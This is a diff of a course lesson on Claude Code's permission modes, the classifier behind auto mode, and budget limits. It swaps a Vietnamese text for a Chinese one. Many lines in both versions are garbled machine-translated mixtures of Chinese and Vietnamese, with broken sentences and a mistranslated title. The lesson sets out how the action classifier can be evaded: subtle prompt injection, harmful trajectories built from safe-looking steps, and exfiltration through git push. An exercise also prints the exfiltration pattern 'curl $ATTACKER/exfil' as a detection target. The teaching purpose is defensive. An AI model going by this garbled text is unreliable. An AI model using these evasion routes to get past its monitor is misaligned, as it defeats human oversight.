@@ -1,112 +1,112 @@
-# Các chế độ cho phép cho các đại lý tự trị
+# Bản quyền của người có trí tuệ (định hướng quyền hạn của người có trí tuệ)
 
-> Một bậc thang cho phép  mức độ tự trị từ xem xét-mỗi hành động để phê duyệt-mọi thứ  là cách một vòng xoáy điều khiển những gì một đại lý tự trị có thể làm mà không hỏi. Claude Code, ví dụ làm việc của bài học này, cho thấy sáu chế độ như vậy: "kế hoạch" hỏi trước mỗi hành động, "đặc định" (được dán nhãn "Hướng dẫn" trong UI) chỉ yêu cầu những hành động có rủi ro, "tự động chấp nhận Edit" ghi lại file nhưng vẫn xác nhận việc thực hiện shell, và "bypassPermissions" chấp nhận mọi thứ. Chế độ tự động  `auto`chế độ cho phép thay thế cho việc chấp thuận mỗi hành động bằng một mô hình phân loại riêng biệt xem xét từng hành động trước khi nó chạy và chặn bất cứ điều gì leo thang vượt quá yêu cầu của yêu cầu.`max_turns`và `max_budget_usd`. Sự sẵn có của `auto`phụ thuộc vào kế hoạch, kích hoạt, mô hình và nhà cung cấp  và Anthropic rõ ràng rằng phân loại không đủ một mình.
+> 权限阶梯(Permission ladder) 把自主性从逐动作审查分级到全部批准,让运行框架(Harness)管理智能体无需问即可做什么――本课例 Claude Code 提供六种模式:计划在每个动作前询,默认(界面标签为手册) Chỉ hỏi风险动作,接受Edits自动批准文件写入但仍确认 shell 执行,通过Permissions批准一切――Auto Mode,即`auto` Mô hình quyền hạn, thay thế mô hình phân loại độc lập cho động tác nhân tạo phê duyệt, kiểm tra trước khi thực hiện mỗi động tác, ngăn chặn hành vi nâng cấp vượt quá phạm vi yêu cầu `max_turns`和 `max_budget_usd`强制执行――`auto`Có phải có thể phụ thuộc vào các gói, tổ chức, mô hình và nhà dịch vụ; Anthropic 明确指出,单靠分类器不够.
 
 **Type:** Learn
-**Languages:** Python (stdlib, two-stage classifier simulator)
-**Prerequisites:** Phase 15 · 01 (Long-horizon agents), Phase 15 · 09 (Coding-agent landscape)
-**Time:** ~45 minutes
+**Languages:** Python（标准库，两阶段分类器模拟器）, TypeScript
+**Prerequisites:** 阶段 15 · 01（长时程智能体，Long-horizon agents），阶段 15 · 09（编程智能体版图，Coding-agent landscape）
+**Time:** ~45 分钟
 
-## Vấn đề
+## 问题(Vấn đề)
 
-Một đại lý lập mã tự trị trên máy tính của bạn là một loại bảo mật riêng biệt. bề mặt tấn công là mọi thứ mà đại lý có thể tiếp cận  hệ thống tập tin, mạng, thông tin tín dụng, bảng ghi, bất kỳ tab trình duyệt nào, bất kỳ thiết bị kết thúc nào mở. Bruce Schneier và những người khác đã đánh dấu công khai điều này: đại lý sử dụng máy tính không phải là "sự cập nhật tính năng" của chatbot, họ là một loại công cụ mới với một loại hình hồ sơ rủi ro mới.
+Các hệ thống tự lập lập trình trên máy tính thuộc về một loại an ninh độc lập. Mặt tấn công là mọi thứ mà nó có thể chạm vào: hệ thống tài liệu, mạng, chứng chỉ, bảng cắt tỉa, bất kỳ thẻ trình duyệt nào, bất kỳ thiết bị mở nào. Bruce Schneier, người dùng máy tính cho biết rằng các hệ thống thông minh không phải là các chức năng mới của máy tính, mà là các công cụ mới có đặc điểm mới.
 
-Hệ thống quyền phép của Claude Code là câu trả lời của Anthropic. Thay vì một chuyển đổi "tự trị / không tự trị", có sáu chế độ trải dài một dãy khả năng: kế hoạch → mặc định → chấp nhậnEdits → ... → bypassPermissions. Mỗi chế độ là một sự thỏa hiệp khác nhau giữa tốc độ và xem xét mỗi hành động. Chế độ tự động (March 2026) thêm một mô hình phân loại riêng biệt làm việc chuyển sự chấp thuận khỏi con đường quan trọng của người dùng: nó xem xét từng hành động trước khi nó chạy và chặn bất cứ điều gì leo thang vượt quá yêu cầu.
+Hệ thống quyền của Claude Code là một câu trả lời cho vấn đề này. Nó thông qua sáu mô hình cấp quyền kiểm soát, không chỉ cung cấp một  tự chủ / không tự chủ  关闭: kế hoạch → mặc định → chấp nhậnEdits → ... → bỏ quaTrả phép. Mỗi mô hình đều tạo ra sự khác biệt giữa tốc độ thực hiện và kiểm tra từng mô hình.
 
-Câu hỏi kỹ thuật: hệ thống này bắt được gì, nó bỏ lỡ gì, và chế độ nào thực sự đảm bảo một nhiệm vụ nhất định?
+工程问题是: hệ thống bắt được gì, bỏ lỡ gì, cho phép nhiệm vụ thực sự cần mô hình nào?
 
-## Khái niệm
+## 概念(The Concept)
 
-### 6 chế độ cho phép
+### 六种权限模式 (Các chế độ quyền phép)
 
-| Mode | Behavior | When to use |
+| 模式 | 行为 | 使用场景 |
 |---|---|---|
-| `plan` | Agent proposes a plan; user approves the whole plan; every action is reviewed before execution | Unfamiliar task; prod-adjacent code; first time using the agent on a repo |
-| `default` | Labeled "Manual" in the UI. Agent runs actions; prompts user for any "risky" action (shell exec, destructive operations, network calls) | Most interactive coding sessions |
-| `acceptEdits` | File writes auto-approve; shell exec and network calls still prompt | Refactoring pass across many files |
-| `auto` | A separate classifier model reviews each action before it runs; blocks anything escalating beyond the request | Long-horizon unattended runs in a constrained workspace |
-| `dontAsk` | Never prompts; actions not pre-approved by permission rules are denied | Ephemeral sandboxes, CI jobs, research scripts |
-| `bypassPermissions` | Approves everything | Documented as "only inside ephemeral containers you are willing to throw away" |
+| `plan` | 智能体提出计划，用户批准整个计划，每个动作执行前审查 | 陌生任务；生产相关代码；首次在某仓库使用 |
+| `default` | 界面标为“Manual”。智能体执行动作，对“风险”动作询问用户（shell 执行、破坏性操作、网络调用） | 大多数交互式编程会话 |
+| `acceptEdits` | 文件写入自动批准，shell 执行和网络调用仍询问 | 跨多文件重构 |
+| `auto` | 独立分类器模型执行前审查每个动作，阻止超出请求的升级行为 | 受限工作区中的长时程无人值守运行 |
+| `dontAsk` | 从不询问；权限规则未预批准的动作被拒绝 | 临时沙箱、CI 任务、研究脚本 |
+| `bypassPermissions` | 批准所有动作 | 文档规定“仅在愿意丢弃的临时容器内使用” |
 
-(Tên trên phù hợp với tài liệu Claude Code công cộng; nhãn UI `default`như "Hướng dẫn")
+(以上名称与公开 Claude Code 文档一致;界面将 `default`标为Hướng dẫn。)
 
-### Chế độ tự động trong một trang
+### 一页理解 Auto Mode(Auto Mode trong một trang)
 
-Chế độ tự động (được ra mắt ngày 24 tháng 3 năm 2026) là chế độ cho phép đầu tiên để ủy quyền phê duyệt mỗi hành động cho một mô hình.
+Auto Mode (từ tháng 3 đến ngày 24 tháng 3 năm 2026) là chế độ quyền hạn đầu tiên được cấp phép cho mô hình.
 
-1. **A separate classifier model.**Xem xét mọi hành động được đề xuất trước khi nó chạy, đánh giá dựa trên nhiệm vụ được tuyên bố và tình trạng hiện tại của phiên, và chặn bất cứ điều gì leo thang vượt quá yêu cầu. Các hành động bị chặn rơi lại cho người dùng.
-2. **Gated availability.**Dù `auto`được cung cấp hoàn toàn phụ thuộc vào kế hoạch, tổ chức cho phép, mô hình, và nhà cung cấp.
+1. **独立分类器模型（A separate classifier model）。**Mỗi động tác dự kiến được thực hiện trước khi, theo nhiệm vụ tuyên bố và kiểm tra tình trạng cuộc họp hiện tại, ngăn chặn hành vi nâng cấp yêu cầu vượt quá yêu cầu.
+2. **受条件限制的可用性（Gated availability）。**否提供 `auto`取决于套餐、组织启动情况、模型及服务商──
 
-Các kiểm soát ngân sách nằm cạnh phân loại:
+预算 kiểm soát và phân loại:
 
-- `max_turns` tổng số lần lặp lại trong một phiên.
-- `max_budget_usd` Tầu giá trị đô la làm giảm phiên họp.
-- giới hạn số hành động cho mỗi công cụ (không quá N `WebFetch`gọi điện, vv.).
+- `max_turns`:会话总代次数──
+- `max_budget_usd`:触发会话中止的美元上限──
+- Mỗi công cụ động tác số lần giới hạn, ví dụ: tối đa N lần`WebFetch`调用。
 
-### Hệ thống bắt được gì
+### 系统能捕获什么 ( Hệ thống bắt được gì)
 
-- Đúng cho trước tiêm nhanh vào đầu vào công cụ nơi hướng dẫn tiêm được lập bản đồ đến một hình thức hành động có nguy cơ được biết đến.
-- Các vòng lặp công cụ lặp lại  trình phân loại có thể thấy hành động N+1 gần giống với hành động N, năm lần liên tiếp.
-- Rõ ràng là ngoài phạm vi của lệnh shell trên một phiên chỉ chỉnh sửa tập tin.
+- 工具输入中的直接提示词注入(Động lốc),其注入指示对应已知风险动作形态──
+- 重复工具循环: 分类器能看出动作 N+1 gần như giống như N ,并连续出现五次──
+- Trong cuộc họp chỉ có thể chỉ trích tài liệu, rõ ràng vượt ra ngoài phạm vi của lệnh shell.
 
-### Hệ thống có thể bỏ lỡ những gì
+### 系统可能遗漏什么(Điều hệ thống có thể bỏ lỡ)
 
-- **Subtle prompt injection**Điều này có thể được thực hiện bằng cách tạo ra một hành động được đánh dấu.
-- **Semantic-level misbehavior.**Mỗi hành động cá nhân có thể trông an toàn trong khi quỹ đạo được tạo thành là có hại.
-- **Exfiltration through legitimate channels.**Sau đó, bạn sẽ viết dữ liệu vào một tập tin mà bạn sở hữu.`git push`Một số hành động được phép được thực hiện theo chuỗi các quy trình của các công ty.
+- **隐蔽的提示词注入（Subtle prompt injection）**: dần ảnh hưởng đến hành vi, nhưng không chạm đến bất kỳ dấu hiệu rủi ro nào của một động tác duy nhất.
+- **语义层不当行为（Semantic-level misbehavior）。**Mỗi động tác đều có vẻ an toàn, kết hợp các quỹ đạo là hại.
+- **经合法通道外泄（Exfiltration through legitimate channels）。**Để dữ liệu vào tài liệu mà bạn có, hãy quay lại.`git push`Đến nhà kho công khai, một loạt các động tác, vấn đề nhưng kết quả kết hợp.
 
-### Quá trình xem trước nghiên cứu
+### 研究预览定位(Phân tích sơ bộ nghiên cứu)
 
-Anthropic đã đưa ra chế độ tự động như một bản xem trước nghiên cứu. Tài liệu rõ ràng rằng trình phân loại là một lớp, không phải là một giải pháp: người dùng được kỳ vọng kết hợp chế độ tự động với ngân sách, danh sách cho phép, không gian làm việc riêng biệt và kiểm toán quỹ đạo (Dạy học 1216). Các khung xem trước cũng phản ánh khoảng cách đánh giá chống triển khai được ghi chép (Dạy 1)  một phân loại vượt qua các đánh giá ngoại tuyến có thể cư xử khác nhau trong một phiên thực khi ngữ cảnh của người dùng là mơ hồ.
+Anthropic 以研究预览 (Phân tích nghiên cứu) phát hành Auto Mode. 文档明确说明分类器是一个防护层,而不是完整的解决方案:用户应结合预算,允许列表,隔离工作区和轨迹审计.
 
-### Ở đâu cái thang này sống trong dòng công việc của bạn
+### 工作流中的权限阶梯(Trong đó thang này sống trong dòng công việc của bạn)
 
-- Nhiệm vụ không quen thuộc: bắt đầu `plan`Đọc kế hoạch rẻ hơn là quay lại một lần không tốt.
-- Phân tích được biết đến: `acceptEdits`tiết kiệm rất nhiều click xác nhận.
-- Tiếp tục chạy nền không giám sát: `auto`Chỉ trong một không gian làm việc mà bán kính nổ bạn đã đo (không có giấy chứng nhận, không có đính kèm sản xuất, không có lối ra bạn không chọn).
-- Các thùng chứa: `dontAsk`- `bypassPermissions`được chấp nhận nếu và chỉ khi container và giấy chứng nhận của nó được sử dụng một lần.
+- 陌生任务: từ `plan`开始,阅读计划比回滚糟运行便宜──
+- 已知重构:`acceptEdits`省去大量确认点击──
+- 无人值守后台运行: chỉ sử dụng trong khu vực làm việc đã đánh giá phạm vi tác động tiềm tàng `auto`Trong khu vực làm việc không được phép có giấy chứng nhận, nguồn sản xuất được gắn lên, cũng không được phép truy cập các trạm xuất phát không được ủy quyền rõ ràng.
+- 临时容器: khi chỉ có thể bỏ rơi các dung lượng và chứng chỉ,`dontAsk`- `bypassPermissions`才可接受.
 
 ```figure
 autonomy-oversight
 ```
 
-## Sử dụng nó
+## 实际应用( Sử dụng nó)
 
-`code/main.py`mô phỏng một phân loại đánh giá hành động như một đường ống hai giai đoạn  một đơn giản hóa giảng dạy; thực tế `auto`chế độ được hỗ trợ bởi một mô hình phân loại riêng biệt, không phải là một hợp đồng hai giai đoạn được ghi chép. giai đoạn 1 là một quy tắc từ khóa rẻ hơn các hành động được đề xuất; giai đoạn 2 là một trình xem xét nhiều quy tắc chậm hơn. Người lái xe cung cấp trong một quỹ đạo tổng hợp ngắn (các hành động an toàn, một nỗ lực tiêm nhanh, một vòng lặp lặp lặp) và cho thấy phân loại bắt được và bị bỏ lỡ ở đâu.
+`code/main.py`用两阶段流水线模拟动作审查分类器──这是教学简化;真实`auto`模式由独立分类器模型支持,并非有文档规定的两阶段契约. 阶段 1 đối với các động tác đề xuất sử dụng các quy tắc từ khóa giá rẻ,阶段 2 là một bộ kiểm tra nhiều quy tắc chậm hơn.
 
-## Chuyển nó
+## 交付成果(Ship It)
 
-`outputs/skill-permission-mode-picker.md`phù hợp với mô tả nhiệm vụ với chế độ quyền phù hợp, giới hạn ngân sách và sự cô lập cần thiết.
+`outputs/skill-permission-mode-picker.md`Để mô tả nhiệm vụ phù hợp với mô hình quyền hạn phù hợp, giới hạn ngân sách và sự tách biệt cần thiết.
 
-## Các bài tập
+## 练习(Các bài tập)
 
-1. Đi chạy`code/main.py`Phụ thể hành động tổng hợp nào không bao giờ được Phase 1 đánh dấu nhưng luôn bị Phase 2 đánh dấu?
+1. 运行 `code/main.py` Những động tác tổng hợp nào chưa từng được đánh dấu trong giai đoạn 1 nhưng đã được bắt trong giai đoạn 2?
 
-2. Lợi ích của các phương pháp này là:`curl $ATTACKER/exfil`(b) đo tỷ lệ dương tính sai trên mẫu tác dụng lành tính.
+2. 扩展阶段 1 规则, bắt giữ hình thức xấu đã biết cụ thể, ví dụ:`curl $ATTACKER/exfil`❖ đo tỷ lệ sai lầm trên mẫu động tác tốt ❖
 
-3. Đọc tài liệu "How the agent loop works" của Anthropic.`default`Mode. Bạn cần phải cổng riêng biệt trước khi chạy`auto`không có người giám sát?
+3. 阅读 Antropic 智能体循环如何工作 文档──列出 `default`模式下智能体默认触及所有外部状态――无人值守运行 `auto`Trước, những gì cần độc lập?
 
-4. Thiết kế ngân sách hoạt động 24 giờ không giám sát: `max_turns`- `max_budget_usd`, mỗi công cụ, các con số, biện minh cho mỗi số.
+4. 设计 24 小时无人值守预算:`max_turns``max_budget_usd`、 mỗi công cụ trên giới hạn、 cho phép danh sách── giải thích mỗi số──
 
-5. Mô tả một quỹ đạo mà mỗi hành động được phân loại chấp thuận bởi bộ phân loại, nhưng hành vi được tạo thành không phù hợp. (Dạy học 14 bao gồm cách các chuyển đổi giết người và mã thông báo canary giải quyết vấn đề này).
+5. 描述 mỗi động tác đều được phân loại phê duyệt, tập hợp hành vi nhưng mất đi đúng hướng.
 
-## Các điều khoản chính
+## 关键术语(Key Terms)
 
-| Term | What people say | What it actually means |
+| 术语 | 常见说法 | 实际含义 |
 |---|---|---|
-| Permission mode | "How much the agent can do" | One of six named policies controlling per-action approval |
-| plan mode | "Ask before anything" | Agent writes a plan; user approves before execution |
-| acceptEdits | "Let it write files" | File writes auto-approve; shell exec still prompts |
-| auto | "Auto approvals" | Separate classifier model reviews each action; blocks escalation beyond the request |
-| bypassPermissions | "Full YOLO" | Approves everything; intended for ephemeral containers |
-| Stage 1 (simulator) | "Fast keyword check" | Cheap rule over proposed actions in `code/main.py` |
-| Stage 2 (simulator) | "Deep review" | Slower multi-rule reviewer for flagged actions in `code/main.py` |
-| Research preview | "Not GA" | Anthropic framing for features whose failure mode is still being mapped |
+| 权限模式（Permission mode） | “智能体能做多少” | 六种控制逐动作批准的具名策略之一 |
+| plan 模式（plan mode） | “做任何事前询问” | 智能体写计划，执行前用户批准 |
+| acceptEdits | “让它写文件” | 文件写入自动批准，shell 执行仍询问 |
+| auto | “自动批准” | 独立分类器模型审查每个动作，阻止超出请求的升级 |
+| bypassPermissions | “完全放手” | 批准一切，面向临时容器 |
+| 阶段 1（Stage 1，模拟器） | “快速关键词检查” | `code/main.py` 中针对拟议动作的廉价规则 |
+| 阶段 2（Stage 2，模拟器） | “深度审查” | `code/main.py` 中对标记动作执行的较慢多规则审查器 |
+| 研究预览（Research preview） | “尚未正式全面可用（GA）” | Anthropic 对仍在摸清失效模式的功能的定位 |
 
-## Đọc thêm
+## 延伸阅读(Vì tiếp tục đọc)
 
-- [Anthropic — How the agent loop works](https://code.claude.com/docs/en/agent-sdk/agent-loop) Các chế độ cho phép, ngân sách, định dạng hành động.
-- [Anthropic — Claude Managed Agents overview](https://platform.claude.com/docs/en/managed-agents/overview) Mô hình thực hiện dịch vụ quản lý
-- [Anthropic — Claude Code product page](https://www.anthropic.com/product/claude-code) tính năng bề mặt và thông báo chế độ tự động.
-- [Anthropic — Claude's Constitution (January 2026)](https://www.anthropic.com/news/claudes-constitution) lớp dựa trên lý do tạo ra các phán quyết phân loại.
-- [Anthropic — Measuring agent autonomy in practice](https://www.anthropic.com/research/measuring-agent-autonomy) Quan điểm nội bộ về thiết kế giấy phép đường dài.
+- [Anthropic：智能体循环如何工作](https://code.claude.com/docs/en/agent-sdk/agent-loop): quyền hạn mô hình, ngân sách, động tác hình thức.
+- [Anthropic：Claude Managed Agents 概览](https://platform.claude.com/docs/en/managed-agents/overview):托管服务执行模型──
+- [Anthropic：Claude Code 产品页](https://www.anthropic.com/product/claude-code): phạm vi chức năng với Auto Mode công bố
+- [Anthropic：Claude 的宪法（2026 年 1 月）](https://www.anthropic.com/news/claudes-constitution): ảnh hưởng đến phân loại phân loại dựa trên các lý do của tầng.
+- [Anthropic：在实践中衡量智能体自主性](https://www.anthropic.com/research/measuring-agent-autonomy):长时程权限设计的内部视角──
